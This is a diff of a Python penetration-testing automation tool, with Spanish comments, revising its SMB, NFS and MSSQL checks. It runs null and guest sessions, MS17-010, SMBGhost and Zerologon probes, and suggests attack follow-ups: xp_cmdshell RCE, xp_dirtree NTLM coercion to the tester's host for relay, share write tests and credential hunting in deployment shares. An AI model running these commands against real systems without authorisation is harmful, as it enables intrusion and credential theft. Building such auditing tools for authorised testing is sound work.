             m = re.match(r"\s*(.+?)\s+(Disk|IPC|Printer)\b\s*(.*)", line)
             if m and m.group(2) != "Disk":
                 m = None
-            if m and m.group(1) not in ("Sharename", "IPC$", "print$"):
+            # ADMIN$/C$ los publica todo Windows: verlos en el listado no dice nada
+            if m and m.group(1) not in ("Sharename", "IPC$", "print$", "ADMIN$", "C$"):
                 res["findings"].append(("media", f"SMB share visible: {m.group(1)}  {m.group(3).strip()}"))
     else:
         res["missing"].append("smbclient")
@@ -6664,9 +6903,9 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         # grupos (incluidos los personalizados, p. ej. 'Interns') y 'querygroupmem' sus miembros —
         # ni el RID cycling de nxc ni este compuesto lo sacaban antes.
         rc, out = run_capture(
-            ["rpcclient", "-U", "", "-N", ip, "-c",
+            ["rpcclient", "-U", "", "-N", ip] + pc + ["-c",
              "srvinfo;querydominfo;netshareenumall;enumdomusers;enumdomgroups;getdompwinfo"], timeout=40)
-        _step(res, f'rpcclient -U "" -N {ip} -c "srvinfo;querydominfo;netshareenumall;enumdomusers;enumdomgroups;getdompwinfo"',
+        _step(res, f'rpcclient -U "" -N {ip}{pcs} -c "srvinfo;querydominfo;netshareenumall;enumdomusers;enumdomgroups;getdompwinfo"',
               rc == 0, out,
               note="sesión nula por RPC: saca de golpe info del servidor, dominio, shares, usuarios, "
                    "grupos y (getdompwinfo) longitud mínima/complejidad de la política de contraseñas")
@@ -6715,16 +6954,22 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         anon_readable = False   # ¿alguna identidad anónima/invitado leyó algo real (share/Null Auth)?
         _spider_ids = []   # [(identidad, [shares legibles reales])]: TODAS las que leen algo (no solo la 1ª)
         _probe_inconclusive = False   # ¿alguna identidad NO llegó a dar respuesta de nxc (timeout/vacío)?
+        _read_by, _write_by = {}, {}   # share → [(identidad, etiqueta)]: un hallazgo por share, no por identidad
+        _ntlm_off, _banner = False, ""
+        _unchecked = []   # lo que quedó sin veredicto: UNA línea al final (y en la cobertura)
         signing = None   # SMB signing requerido: lo imprime el banner de nxc SIEMPRE, incluso si
         # el login de esta identidad falla — basta con leerlo de la 1ª respuesta que lo traiga.
         smbv1 = None     # SMBv1 habilitado: mismo banner, misma lógica de "leerlo una vez".
         for user, lbl in NXC_ANON_IDS:
-            rc, out = run_capture([nxc, "smb", ip, "-u", user, "-p", "", "--shares"], timeout=60)
+            rc, out = run_capture([nxc, "smb", ip] + pargs + ["-u", user, "-p", "", "--shares"], timeout=60)
             # nxc termina con 0 aunque el login falle (NTLM desactivado, STATUS_NOT_SUPPORTED…).
-            _step(res, f"{nxc} smb {ip} -u '{user}' -p '' --shares", rc == 0 and _nxc_ok(out), out,
+            _step(res, f"{nxc} smb {ip}{pa} -u '{user}' -p '' --shares", rc == 0 and _nxc_ok(out), out,
                   note=f"listar comparticiones y permisos como {lbl} (muchos SMB dejan abierta la sesión nula/invitado)")
             if rc is None or not re.search(r"\[[-+*]\]", out or ""):
                 _probe_inconclusive = True
+            _ntlm_off = _ntlm_off or "(NTLM:False)" in (out or "")
+            if "(name:" in (out or ""):
+                _banner = out
             if signing is None:
                 signing = _parse_nxc_signing(out)
             if smbv1 is None:
@@ -6746,40 +6991,24 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 # suelto (no DC) nadie más los lanza → ahí sí aportan como next-step.
                 if not is_domain_controller(services):
                     _attach_cmd(res, _emptylogin_f, [
-                        f"nxc smb {ip} -u {shlex.quote(user or 'USER')} -p '' --users --rid-brute"
+                        f"nxc smb {ip}{pa} -u {shlex.quote(user or 'USER')} -p '' --users --rid-brute"
                         "   # identidad con contraseña vacía: enumera usuarios locales y RIDs por SAMR"])
             # Solo cuenta como lectura un share REAL: 'IPC$ READ' (lo tiene hasta la sesión nula de un
             # DC cerrado) no es botín, y antes fijaba spider_out/anon_readable con ese único share y
             # dejaba sin recorrer los shares legibles de las identidades siguientes (auditoría SMB 1.4/1.9).
             _rshares = _smb_readable_shares(out)
+            _wshares = [sh for sh in _smb_writable_shares(out) if sh not in _ADMIN_SHARES]
+            # 'Administrator' sin contraseña desviado a Guest es el invitado otra vez, no otra identidad
+            _as_guest = user.lower() not in ("", "guest") and "(Guest)" in out
+            for _found, _by in ((_rshares, _read_by), (_wshares, _write_by)):
+                for _sh in _found:
+                    if not (_as_guest and _sh in _by):
+                        _by.setdefault(_sh, []).append((user, "invitado (guest mapping)" if _as_guest else lbl))
             if _rshares:
                 anon_readable = True
-                _read_f = f"SMB: al menos un share legible (READ) vía {lbl}"
-                res["findings"].append(("alta", _read_f))
                 _spider_ids.append((user, _rshares))
-                # Sin un next-step explícito, este hallazgo (sin CVE/ataque fuerte en el texto)
-                # caía al fallback genérico de quick_wins/_cmds_for: "primeros N del pool
-                # combinado SMB+LDAP" — y ese pool, en un DC con credenciales aportadas, trae el
-                # Kerberoast/AS-REP CREDENCIALIZADO de LDAP (de un hallazgo totalmente distinto)
-                # por delante. Visto en vivo (HTB real, operador: "eso no debería estar ahí"): el
-                # share legible por guest mostraba 'impacket-GetNPUsers'/'GetUserSPNs' con una
-                # credencial de dominio real, sin ninguna relación con el share. _attach_cmd ata
-                # el paso de verdad (navegar el share a mano) a ESTE hallazgo.
-                if _rshares:
-                    _rauth = "-N" if not user else f"-U {shlex.quote(user + '%')}"
-                    _attach_cmd(res, _read_f, [
-                        f"smbclient {_rauth} //{ip}/{shlex.quote(_rshares[0])} -c 'recurse ON;prompt OFF;ls'"
-                        "   # navega el share a mano (NETLOGON/SYSVOL/Users primero) antes de automatizar nada"])
-            _wshares = _smb_writable_shares(out)
-            if _wshares:
+            if _smb_writable_shares(out):
                 anon_readable = True
-                _write_f = f"SMB: al menos un share escribible (WRITE) vía {lbl}"
-                res["findings"].append(("alta", _write_f))
-                # Mismo motivo que arriba (READ): sin esto cae al mismo fallback de pool mezclado.
-                _wauth = "-N" if not user else f"-U {shlex.quote(user + '%')}"
-                _attach_cmd(res, _write_f, [
-                    f"smbclient {_wauth} //{ip}/{shlex.quote(_wshares[0])} -c 'put test.txt test.txt'"
-                    "   # prueba de escritura real antes de plantar nada: confirma el share y si algo lo ejecuta (wwwroot/cron/script de login)"])
             if user == "" and re.search(r"Null Auth:\s*True", out, re.I):
                 # OJO: 'Null Auth:True' solo significa que el DC ACEPTA un bind nulo (lo hace casi
                 # TODO DC, incluso endurecidos), NO que autorice lectura anónima. Ponía
@@ -6791,6 +7020,31 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 res["findings"].append(("media", "SMB: autenticación nula aceptada (Null Auth: True)"))
             if working is None and _nxc_ok(out):
                 working = user
+        _read_findings = []   # (texto, shares): para anotar lo que el botín no llegue a revisar
+        for _by, _what in ((_read_by, "legible (READ)"), (_write_by, "escribible (WRITE)")):
+            _groups = {}
+            for _sh, _ids in _by.items():
+                _groups.setdefault(tuple(_ids), []).append(_sh)
+            for _ids, _names in _groups.items():
+                _share_f = (f"SMB: al menos un share {_what} vía {', '.join(lbl for _u, lbl in _ids)}: "
+                            + ", ".join(_names[:8]) + (" …" if len(_names) > 8 else ""))
+                res["findings"].append(("alta", _share_f))
+                _who = _ids[0][0]
+                _sauth = pcs.lstrip() + (" " if pcs else "") + ("-N" if not _who else f"-U {shlex.quote(_who + '%')}")
+                _unc = f"//{ip}/{shlex.quote(_names[0])}"
+                # Sin next-step propio, el hallazgo caía al fallback genérico de quick_wins y enseñaba
+                # el roasting de otro protocolo (visto en vivo).
+                if _by is _read_by:
+                    _read_findings.append((_share_f, _names))
+                    _attach_cmd(res, _share_f, [
+                        f"smbclient {_sauth} {_unc} -c 'recurse ON;prompt OFF;ls'"
+                        "   # navega el share a mano (NETLOGON/SYSVOL/Users primero) antes de automatizar nada"])
+                else:
+                    _attach_cmd(res, _share_f, [
+                        f"smbclient {_sauth} {_unc} -c 'put test.txt test.txt'"
+                        "   # prueba de escritura real antes de plantar nada: confirma el share y si algo lo ejecuta (wwwroot/cron/script de login)"])
+        if signing is None and smbv1 is None:
+            _unchecked.append("firma SMB y SMBv1 (nxc no mostró el banner)")
         if smbv1 is True:
             res["findings"].append(("media",
                 "SMB: SMBv1 habilitado — protocolo legacy inseguro (superficie de EternalBlue/MS17-010 "
@@ -6815,7 +7069,7 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # porque fp_smb no sabe nada de MSRPC (cada fp_* es independiente).
             res["_signing_disabled"] = True
         # Spidering de los shares legibles (solo lectura) para localizar botín
-        if _spider_ids and have("smbclient"):
+        if _spider_ids:
             # share → identidad que lo lee (la 1ª que lo ve; las siguientes añaden los que la anterior
             # no veía: p. ej. la sesión nula solo IPC$ y guest sí 'Public').
             _share_user = {}
@@ -6823,8 +7077,6 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 for _sh in _sid_shares:
                     _share_user.setdefault(_sh, _sid_user)
             shares = list(_share_user)
-            if shares:
-                res["findings"].append(("info", f"SMB: spidering de {min(len(shares), 5)} share(s) legible(s): {', '.join(shares[:5])}"))
             # WDS/MDT/SCCM: un share de despliegue legible casi siempre esconde la cuenta de unión al
             # dominio (Bootstrap.ini/CustomSettings.ini/unattend.xml, a veces en Base64) → credencial AD.
             _dep = _deploy_shares(shares)
@@ -6836,6 +7088,8 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 # sugería '-U Administrator' para un share leído por sesión nula)
                 _dep_u = _share_user.get(_dep[0], "")
                 _dep_a = "-N" if not _dep_u else f"-U {shlex.quote(_dep_u + '%')}"
+                if pcs:
+                    _dep_a = f"{pcs.lstrip()} {_dep_a}"
                 _dep_cmds = [
                     f"smbclient {shlex.quote('//' + ip + '/' + _dep[0])} {_dep_a} -c 'recurse ON; prompt OFF; mget *'   # baja el share de despliegue",
                     "grep -rinaE 'UserID|UserPassword|DomainAdmin|AdminPassword|JoinAccount|Pass(word)?=' . "
@@ -6845,23 +7099,37 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                 ]
                 res["next"] += _dep_cmds
                 _attach_cmd(res, _dep_f, _dep_cmds)
-            for share in shares[:5]:
-                _smb_spider(res, ip, share, _share_user[share])
+            if have("smbclient"):
+                _listed = []
+                for share in shares[:5]:
+                    if _smb_spider(res, ip, share, _share_user[share], port=sport):
+                        _listed.append(share)
+                    elif not LOOT:     # con botín, el hueco lo deja él
+                        _loot_gap(res, "", share, "no se pudo listar")
+                if _listed:
+                    res["findings"].append(("info", f"SMB: spidering de {len(_listed)} share(s) legible(s): {', '.join(_listed)}"))
+            else:
+                res["missing"].append("smbclient")
+                if LOOT or not SPIDER:     # con --no-loot --spider, nxc sí los recorre
+                    for share in shares:
+                        _loot_gap(res, "", share, "falta smbclient")
             # BOTÍN (por defecto): DESCARGA (solo lectura) los ficheros bajo el cap de tamaño de
             # CADA share legible y hace grep LOCAL de su CONTENIDO (+ marca binarios de alto valor
             # por nombre). Lee DENTRO de los ficheros, no solo sus nombres. Va a su propia sección
             # del informe ("🗂️ Botín de shares SMB") para no mezclarse con el ruido de SMB.
-            if LOOT and shares:
+            if LOOT and have("smbclient"):
                 _loot_fp = _fp("smb-loot", "🗂️ Botín de shares SMB (contenido descargado, solo lectura)", res["ports"])
-                for share in shares:
-                    _loot_share(_loot_fp, ip, share, _smbclient_auth(_share_user[share]), base)
-                if _loot_fp["findings"]:
+                _pending = _loot_shares(_loot_fp, ip, shares, lambda sh: _smbclient_auth(_share_user[sh]), base,
+                                        port=sport)
+                _note_unreviewed(res, _read_findings, _pending)
+                _drop_spider_dups(res, _loot_fp)
+                # con pasos o huecos, aunque no haya hallazgos: si no, un botín fallido desaparece
+                if _loot_fp["findings"] or _loot_fp["steps"] or _loot_fp.get("gaps"):
                     res["_loot_fp"] = _loot_fp
-            # nxc content-spider: SOLO con --no-loot. Si el botín está activo (por defecto) ya lee
-            # dentro de los ficheros, así que el spider de contenido de nxc sería ruido duplicado.
-            elif SPIDER and shares:
+            # nxc content-spider: con --no-loot, o si falta smbclient (no lo necesita).
+            elif SPIDER:
                 for su in dict.fromkeys(_share_user.values()):
-                    _nxc_spider(res, nxc, ip, ["-u", su, "-p", ""], f"-u {shlex.quote(su)} -p ''",
+                    _nxc_spider(res, nxc, ip, pargs + ["-u", su, "-p", ""], f"{pa.lstrip()} -u {shlex.quote(su)} -p ''".lstrip(),
                                 [sh for sh in shares if _share_user[sh] == su], SPIDER_PATTERN)
         # ms17-010 (EternalBlue, CVE-2017-0143/0144/...)/smbghost (CVE-2020-0796)/webdav: CUALQUIER
         # host SMB (Windows suelto o DC, a diferencia de Zerologon que es SOLO de un DC) — por eso
@@ -6879,15 +7147,17 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         #     IPC$ (indica el servicio WebClient activo) — vector de coacción NTLM alternativo al
         #     spooler/EFSR (ver fp_msrpc): fuerza al equipo a autenticarse por HTTP en vez de SMB.
         if not _is_samba(ports):
-            rc, out17 = _run_capture_retry([nxc, "smb", ip, "-u", "", "-p", "", "-M", "ms17-010"], timeout=60)
+            rc, out17 = _run_capture_retry([nxc, "smb", ip] + pargs + ["-u", "", "-p", "", "-M", "ms17-010"], timeout=60)
             vuln17 = "VULNERABLE to MS17-010" in (out17 or "")
-            _unchecked_finding(res, "ms17-010", out17)
+            if (_unchecked_finding(res, "ms17-010", out17)
+                    or not (vuln17 or "does NOT appear" in (out17 or "") or _smb_module_ran(rc, out17, session=False))):
+                _unchecked.append("ms17-010")
             # DoublePulsar poco fiable upstream: nxc construye esa línea con key.decode() sobre un int
             # (AttributeError), así que puede NO imprimirse o salir dentro de un traceback — se exige que
             # NO venga de un crash para no flipar el 'YA INFECTADO' por un error de nxc (#24).
             dpulsar = ("INFECTED with DoublePulsar" in (out17 or "")
                        and "Traceback" not in (out17 or "") and "AttributeError" not in (out17 or ""))
-            _step(res, f"{nxc} smb {ip} -u '' -p '' -M ms17-010", vuln17, out17,
+            _step(res, f"{nxc} smb {ip}{pa} -u '' -p '' -M ms17-010", vuln17, out17,
                   note="CVE-2017-0143/0144/0145/0146/0147/0148 (EternalBlue): ¿es vulnerable a RCE sin autenticar? Comprobación de solo lectura, SIN credenciales")
             if vuln17:
                 res["findings"].append(("critica",
@@ -6902,11 +7172,17 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # OJO: smbghost/webdav NO van por _run_capture_retry — solo imprimen salida cuando SÍ hay
             # hallazgo (smbghost: "Potentially vulnerable…" o nada; webdav: "WebClient Service…" o nada),
             # así que la salida vacía es un resultado VÁLIDO ("no vulnerable"), no un blip que reintentar.
-            rc, outgh = run_capture([nxc, "smb", ip, "-u", "", "-p", "", "-M", "smbghost"], timeout=30)
-            vulngh = "Potentially vulnerable to SMBGhost" in (outgh or "")
-            _unchecked_finding(res, "smbghost", outgh)
-            _step(res, f"{nxc} smb {ip} -u '' -p '' -M smbghost", vulngh, outgh,
-                  note="CVE-2020-0796 (SMBGhost): ¿dialecto SMB 3.1.1 con compresión activada? Comprobación de solo lectura, SIN credenciales")
+            # smbghost.py abre su propio socket al 445 (--port no le llega): sin 445 no se puede.
+            vulngh = False
+            if sport:
+                _unchecked.append("smbghost (el módulo de nxc solo conecta al 445)")
+            else:
+                rc, outgh = run_capture([nxc, "smb", ip, "-u", "", "-p", "", "-M", "smbghost"], timeout=30)
+                vulngh = "Potentially vulnerable to SMBGhost" in (outgh or "")
+                if _unchecked_finding(res, "smbghost", outgh) or not (vulngh or _smb_module_ran(rc, outgh, session=False)):
+                    _unchecked.append("smbghost")
+                _step(res, f"{nxc} smb {ip} -u '' -p '' -M smbghost", vulngh, outgh,
+                      note="CVE-2020-0796 (SMBGhost): ¿dialecto SMB 3.1.1 con compresión activada? Comprobación de solo lectura, SIN credenciales")
             if vulngh:
                 # BUG real corregido aquí (operador real: build 20348 = Server 2022 mostró el mismo
                 # "Potentially vulnerable" de nxc, pero el PoC real de RCE (chompie1337) falló limpio
@@ -6969,10 +7245,11 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                     "tener ejecución en el Windows: compílalo ahí (proyecto de Visual Studio, cve-2020-0796-local.sln)",
                 ])
 
-            rc, outwd = run_capture([nxc, "smb", ip, "-u", "", "-p", "", "-M", "webdav"], timeout=30)
+            rc, outwd = run_capture([nxc, "smb", ip] + pargs + ["-u", "", "-p", "", "-M", "webdav"], timeout=30)
             webdav_on = "WebClient Service enabled on" in (outwd or "")
-            _unchecked_finding(res, "webdav", outwd)
-            _step(res, f"{nxc} smb {ip} -u '' -p '' -M webdav", webdav_on, outwd,
+            if _unchecked_finding(res, "webdav", outwd) or not (webdav_on or _smb_module_ran(rc, outwd)):
+                _unchecked.append("webdav")
+            _step(res, f"{nxc} smb {ip}{pa} -u '' -p '' -M webdav", webdav_on, outwd,
                   note="¿está el servicio WebClient (cliente WebDAV) activo? Vector de coacción NTLM alternativo "
                        "al spooler/EFSR: fuerza al equipo a autenticarse por HTTP en vez de SMB")
             if webdav_on:
@@ -6997,9 +7274,9 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         # ioxidresolver: RPC anónimo a MS-OXID para identificar interfaces adicionales del host
         # (equipos multi-homed, VPNs, VLANs internas que nmap no vería desde fuera).
         _anon_mods = ("enum_ca", "ioxidresolver")
-        rc, _aout = run_capture([nxc, "smb", ip, "-u", "", "-p", ""] + [a for m in _anon_mods for a in ("-M", m)],
+        rc, _aout = run_capture([nxc, "smb", ip] + pargs + ["-u", "", "-p", ""] + [a for m in _anon_mods for a in ("-M", m)],
                                 timeout=60)
-        _ashown = f"{nxc} smb {ip} -u '' -p '' " + " ".join(f"-M {m}" for m in _anon_mods)
+        _ashown = f"{nxc} smb {ip}{pa} -u '' -p '' " + " ".join(f"-M {m}" for m in _anon_mods)
         _aper = _nxc_split_by_module(_aout or "", _anon_mods)
         _ahit = False
         _step(res, _ashown, False, _aout or "",
@@ -7029,6 +7306,12 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                     + ", ".join(others[:5]) + (" …" if len(others) > 5 else "")
                     + " — superficie para pivoting lateral si alguna es alcanzable"))
         res["steps"][-1]["ok"] = _ahit
+        # enum_ca calla cuando no hay CA: solo su fallo o que no llegara a correr cuentan como sin comprobar
+        if not _is_samba(ports):      # AD CS y OXID son de Windows: en Samba no hay nada que dejar pendiente
+            if not ca_info["found"] and (not _smb_module_ran(rc, _aout, session=False) or "Protocol failed" in _aper["enum_ca"]):
+                _unchecked.append("enum_ca")
+            if not ioxid_ips:       # siempre devuelve al menos una 'Address:' cuando responde
+                _unchecked.append("ioxidresolver")
         if is_domain_controller(services):
             # Zerologon (CVE-2020-1472): SIN credenciales, contra CUALQUIER DC (parcheado o
             # no — nxc hace la comprobación, no el exploit). Es de los primeros checks que
@@ -7050,16 +7333,21 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # que con agotar intentos de verdad. El timeout se sube de 60s a 120s como margen de
             # seguridad igualmente — no hace daño — pero si se repite, el problema de fondo
             # probablemente sea contención/carga durante el escaneo, no el propio check.
-            zlog_timeout = 120
+            zlog_timeout = 300   # parcheado = 2000 intentos de dos RPC: por VPN no cabían en 120s
             # _run_capture_retry (no run_capture): zerologon SIEMPRE imprime algo ("VULNERABLE" o
             # "Attack failed. Target is probably patched."), así que una salida VACÍA es el blip
             # transitorio que el propio comentario de arriba documentó (un caso real dio salida
             # completamente vacía con 60s) → reintentar antes de leerlo como "no vulnerable" evita
             # tirar en silencio el crítico más importante del run.
-            rc, zout = _run_capture_retry([nxc, "smb", ip, "-u", "", "-p", "", "-M", "zerologon"], timeout=zlog_timeout)
+            rc, zout = _run_capture_retry([nxc, "smb", ip] + pargs + ["-u", "", "-p", "", "-M", "zerologon"],
+                                          timeout=zlog_timeout)
             zvuln = "VULNERABLE" in (zout or "")
-            _step(res, f"{nxc} smb {ip} -u '' -p '' -M zerologon", zvuln, zout,
+            _step(res, f"{nxc} smb {ip}{pa} -u '' -p '' -M zerologon", zvuln, zout,
                   note="CVE-2020-1472: ¿el DC es vulnerable a Zerologon? Comprobación de solo lectura, SIN credenciales — nxc no explota, solo confirma")
+            # Tres desenlaces: vulnerable, parcheado, o sin veredicto (corte, error, módulo sin ejecutar).
+            if not zvuln and "Attack failed. Target is probably patched" not in (zout or ""):
+                _unchecked.append("Zerologon")
+                res["next"].append(f"nxc smb {ip}{pa} -u '' -p '' -M zerologon   # quedó sin veredicto: repite y espera al final")
             if zvuln:
                 res["findings"].append(("critica",
                     "SMB: Zerologon (CVE-2020-1472, CVSS 10.0 — el máximo posible) — el DC es VULNERABLE "
@@ -7085,14 +7373,29 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # no los lanzamos (ruido) y dejamos indicado que hacen falta credenciales. La Fase 5d
             # SÍ las usa de verdad: -u/-p/-H enumeran CON la credencial, no como null/guest.
             if working is not None:
-                _smb_ad_enum(res, nxc, ip, working, anon_readable=anon_readable, base=base)
+                _smb_ad_enum(res, nxc, ip, working, anon_readable=anon_readable, base=base, port_args=pargs)
+            elif _ntlm_off:
+                res["findings"].append(("info", "DC con NTLM desactivado: la sesión nula/invitado no se puede "
+                                        "comprobar así y la enum AD necesita credenciales por Kerberos"))
+                _n, _d = re.search(r"\(name:([^)]+)\)", _banner), re.search(r"\(domain:([^)]+)\)", _banner)
+                _fqdn = f"{_n.group(1)}.{_d.group(1)}" if _n and _d else "FQDN_DEL_DC"
+                res["next"].append(f"nxc smb {_fqdn}{pa} -u USER -p PASS -k --users --groups --pass-pol --rid-brute"
+                                   "   # NTLM desactivado: Kerberos y el FQDN del DC")
             else:
                 if _probe_inconclusive:
                     # alguna identidad no respondió (timeout/salida vacía): NO se puede afirmar que no entren
                     res["findings"].append(("info", "DC detectado; no se pudo comprobar la sesión anónima (nxc no respondió a algún sondeo --shares: timeout o salida vacía) → repítelo a mano; la enum AD necesita sesión o credenciales"))
                 else:
                     res["findings"].append(("info", "DC detectado pero SIN sesión anónima (null/guest no entran) → la enum AD necesita credenciales"))
-                res["next"].append(f"nxc smb {ip} -u USER -p PASS --users --groups --pass-pol --rid-brute   # enum AD con credenciales (o pásaselas a palantir con -u/-p para la Fase 5d)")
+                res["next"].append(f"nxc smb {ip}{pa} -u USER -p PASS --users --groups --pass-pol --rid-brute   # enum AD con credenciales (o pásaselas a palantir con -u/-p para la Fase 5d)")
+        # Fuera de un DC, la sesión nula pura no tenía ni enum ni sugerencia (con invitado ya se sugiere)
+        elif working == "":
+            _smb_local_enum(res, nxc, ip, base, pargs)
+        if _unchecked:
+            _list = ", ".join(_unchecked)
+            res["findings"].append(("info", f"SMB (sin credenciales): NO comprobado — {_list}: sin veredicto "
+                                    "(timeout, error o el módulo no llegó a ejecutarse); que no salga nada no significa que no lo sea"))
+            _add_gap(res, f"SMB sin credenciales: NO comprobado — {_list}.")
     elif have("smbmap"):
         rc, out = run_capture(["smbmap", "-H", ip], timeout=60)
         _step(res, f"smbmap -H {ip}", rc == 0, out,
@@ -7166,7 +7469,8 @@ def fp_nfs(ip, ports, services, host, deep):
             if _nfs_hits:
                 _top = _nfs_hits[:8]
                 _nfsls_f = (f"NFS nfs-ls: {len(_nfs_hits)} fichero(s) sensibles SIN MONTAR — "
-                    + "; ".join(f"{h['name']} (UID={h['uid']}, {', '.join(h['reasons'])})" for h in _top))
+                    + "; ".join(f"{h['volume'].rstrip('/') + '/' if h['volume'] else ''}{h['name']} "
+                                f"(UID={h['uid']}, {', '.join(h['reasons'])})" for h in _top))
                 res["findings"].append(("alta", _nfsls_f))
                 # UIDs no-triviales → recomendación "crea user local con UID X"
                 _uids = sorted({h['uid'] for h in _top if h['uid'] not in (0,)})
@@ -8642,26 +8946,33 @@ def fp_mssql(ip, ports, services, host, deep):
     un intento por cuenta — no es fuerza bruta."""
     res = _fp("mssql", "MSSQL", [p["port"] for p in ports])
     nxc = nxc_bin()
+    # instancia en puerto dinámico (sin 1433): sin --port, nxc y mssqlclient van a uno cerrado
+    _pn = {p["port"] for p in ports}
+    mport = None if not _pn or 1433 in _pn else min(_pn)
+    pargs = ["--port", str(mport)] if mport else []
+    pa = f" --port {mport}" if mport else ""
+    ipa = f" -port {mport}" if mport else ""      # impacket-mssqlclient
     if nxc:
         _mssql_auth_ok = False
         _mssql_auth_user = None
         for user, lbl in (("sa", "'sa' sin contraseña"), ("", "sesión nula (Windows auth)")):
             # 'sa' es una cuenta SQL local: sin --local-auth nxc la autentica como DOMINIO\sa (Windows auth)
             _la = ["--local-auth"] if user == "sa" else []
-            rc, out = run_capture([nxc, "mssql", ip, "-u", user, "-p", ""] + _la, timeout=40)
+            rc, out = run_capture([nxc, "mssql", ip, "-u", user, "-p", ""] + pargs + _la, timeout=40)
             ok = _nxc_ok(out)
-            _step(res, f"{nxc} mssql {ip} -u '{user}' -p ''" + "".join(" " + x for x in _la), ok, out,
+            _step(res, f"{nxc} mssql {ip}{pa} -u '{user}' -p ''" + "".join(" " + x for x in _la), ok, out,
                   note=f"probar {lbl} (MSSQL a menudo trae 'sa' sin contraseña → xp_cmdshell → RCE)")
             if re.search(r"\(Pwn3d!\)", out) or ok:
                 _mssql_login_f = f"MSSQL: login como {lbl} (posible RCE vía xp_cmdshell)"
                 res["findings"].append(("critica", _mssql_login_f))
-                _mssql_x = f"nxc mssql {ip} -u {user or 'USER'} -p '' -x 'whoami'   # si hay exec habilitado, RCE"
+                _lat = " --local-auth" if user == "sa" else ""
+                _mssql_x = f"nxc mssql {ip}{pa} -u {user or 'USER'} -p ''{_lat} -x 'whoami'   # si hay exec habilitado, RCE"
                 res["next"].append(_mssql_x)
                 _attach_cmd(res, _mssql_login_f, [
                     _mssql_x,
-                    f"impacket-mssqlclient {user or 'sa'}:''@{ip}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
-                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
-                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
+                    f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
+                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
+                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
                 _mssql_auth_ok = True
                 _mssql_auth_user = user
                 break
@@ -8672,8 +8983,8 @@ def fp_mssql(ip, ports, services, host, deep):
         if _mssql_auth_ok:
             _m_auth = _mssql_auth_user or "sa"
             _mssql_mods = ("enum_logins", "enum_links", "enum_impersonate", "mssql_cbt")
-            rc, _mout, _ = _run_nxc_mods(res, [nxc, "mssql", ip, "-u", _m_auth, "-p", ""] + (["--local-auth"] if _m_auth == "sa" else []), _mssql_mods, 120)
-            _mshown = f"{nxc} mssql {ip} -u {shlex.quote(_m_auth)} -p '' " + " ".join(f"-M {m}" for m in _mssql_mods)
+            rc, _mout, _ = _run_nxc_mods(res, [nxc, "mssql", ip, "-u", _m_auth, "-p", ""] + pargs + (["--local-auth"] if _m_auth == "sa" else []), _mssql_mods, 120)
+            _mshown = f"{nxc} mssql {ip}{pa} -u {shlex.quote(_m_auth)} -p '' " + " ".join(f"-M {m}" for m in _mssql_mods)
             _mper = _nxc_split_by_module(_mout or "", _mssql_mods)
             _mhit = False
             _step(res, _mshown, False, _mout or "",
@@ -8695,7 +9006,7 @@ def fp_mssql(ip, ports, services, host, deep):
                            "sp_linkedservers lista también la propia instancia: descártala)")
                 res["findings"].append(("alta", _ml_txt))
                 _attach_cmd(res, _ml_txt, [
-                    f"impacket-mssqlclient {_m_auth}:''@{ip}   # luego: EXECUTE('xp_cmdshell ''whoami''') AT [{links[0]}]   # paso MANUAL (si el linked corre sysadmin)"])
+                    f"impacket-mssqlclient {_m_auth}:''@{ip}{ipa}   # luego: EXECUTE('xp_cmdshell ''whoami''') AT [{links[0]}]   # paso MANUAL (si el linked corre sysadmin)"])
             imps = _parse_enum_impersonate(_mper["enum_impersonate"])
             if imps:
                 _mhit = True
@@ -8707,7 +9018,7 @@ def fp_mssql(ip, ports, services, host, deep):
                            "Se confirma con nxc -M mssql_priv (ACTION=enum_priv) o a mano")
                 res["findings"].append(("alta", _mi_txt))
                 _attach_cmd(res, _mi_txt, [
-                    f"nxc mssql {ip} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
+                    f"nxc mssql {ip}{pa} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
             # Channel Binding: si NO está activo, los logins NTLM son relayables
             # (mssql_cbt solo existe en la rama de desarrollo de nxc; ver _parse_mssql_cbt)
             if _parse_mssql_cbt(_mper["mssql_cbt"]) is True:
@@ -8720,9 +9031,9 @@ def fp_mssql(ip, ports, services, host, deep):
